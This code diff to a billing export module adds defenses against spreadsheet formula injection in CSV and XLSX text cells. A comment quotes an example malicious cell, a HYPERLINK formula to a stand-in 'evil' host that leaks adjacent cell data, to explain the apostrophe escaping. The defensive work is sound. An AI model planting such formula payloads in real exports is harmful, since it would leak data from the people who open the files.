@@ -40,7 +40,9 @@ MEDIA_TYPES: dict[str, str] = {
 
 # A statement PDF is a paginated document, not a data dump — past this many rows
 # the export is truncated (with a note on the page) and the user is pointed at
-# the spreadsheet formats, which are uncapped.
+# the spreadsheet formats, whose ceiling is an order of magnitude higher (see
+# ``_EXPORT_MAX_ROWS`` in the billing endpoints).  A spreadsheet is never
+# silently shortened: a period over that ceiling is refused outright.
 PDF_MAX_ROWS = 5000
 
 # Wordmark size in the statement header (px), preserving the 1036:157 aspect.
@@ -54,7 +56,8 @@ class ExportColumn:
 
     ``kind`` decides how the raw row value is rendered per format:
 
-    * ``text``     — ``str(value)`` ("" for None)
+    * ``text``     — ``str(value)`` ("" for None), formula-neutralized for
+      the spreadsheet formats
     * ``money``    — integer **cents**
     * ``datetime`` — an aware/naive ``datetime`` (rendered in UTC)
     """
@@ -73,6 +76,23 @@ def _money_str(cents: Any, *, symbol: bool) -> str:
     return f"${amount:,.2f}" if symbol else f"{amount:.2f}"
 
 
+# Excel and Sheets read a leading =, +, -, @, tab or CR as the start of a
+# formula, and openpyxl goes further: it binds any multi-character string
+# starting with "=" as a real formula cell rather than text.  Text columns carry
+# user-supplied data (a ledger description embeds a driver/candidate name, a
+# carrier name is free text), so an unescaped cell like
+# ``=HYPERLINK("https://evil/"&A2,"Open")`` would execute on the owner's machine
+# when they open the download — and CSV ships a BOM precisely so Excel opens it.
+# A leading apostrophe is the standard defusal: Excel strips it on display and
+# keeps the value inert.
+_FORMULA_LEADERS = frozenset("=+-@\t\r")
+
+
+def _neutralize(text: str) -> str:
+    """Defuse a cell a spreadsheet would otherwise interpret as a formula."""
+    return f"'{text}" if text[:1] in _FORMULA_LEADERS else text
+
+
 def _cell(column: ExportColumn, value: Any, *, fmt: ExportFormat) -> Any:
     """Render one value for one format (XLSX keeps native numbers/datetimes)."""
     if value is None:
@@ -89,7 +109,10 @@ def _cell(column: ExportColumn, value: Any, *, fmt: ExportFormat) -> Any:
         if fmt == "pdf":
             return moment.strftime("%b %d, %Y %H:%M")
         return moment.strftime("%Y-%m-%d %H:%M:%S")
-    return str(value)
+    text = str(value)
+    # Money/datetime cells are machine-generated and must stay re-importable;
+    # only free text needs defusing, and only where a spreadsheet reads it.
+    return _neutralize(text) if fmt in ("csv", "xlsx") else text
 
 
 def build_csv(columns: list[ExportColumn], rows: list[dict[str, Any]]) -> bytes:
